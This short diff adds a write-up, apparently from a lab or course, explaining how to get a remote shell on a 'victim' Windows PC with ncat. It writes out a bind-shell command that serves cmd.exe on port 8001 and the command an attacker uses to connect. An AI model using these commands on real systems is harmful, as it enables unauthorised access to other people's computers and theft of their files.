@@ -1,0 +1,4 @@
+By using ncat, we are able to obtain a shell of the victims computer and exfiltrate data from their computer to mine, the attacker. this can be done by running a few commands to bypass the firewall protecting and gaining access to the victims computer and files. 
+In our scenario, a victim would input ncat -l 8001 -e cmd.exe -v. this enables listening on the port 8001 which our attacker will connect to.
+The attacker would then put ncat.x.x.x.x 8001. The Xs in this command will be replaced with the victims IP address. The attacker is connecting to the port 8001 with this command.
+The victim will then see a prompt appear on their device and the attacker is now in. This can be checked by the attacker inputting ipconfig to the terminal. This ip should show as the victims ip address. once this is completed, the attacker now has full access to the victims computer. 
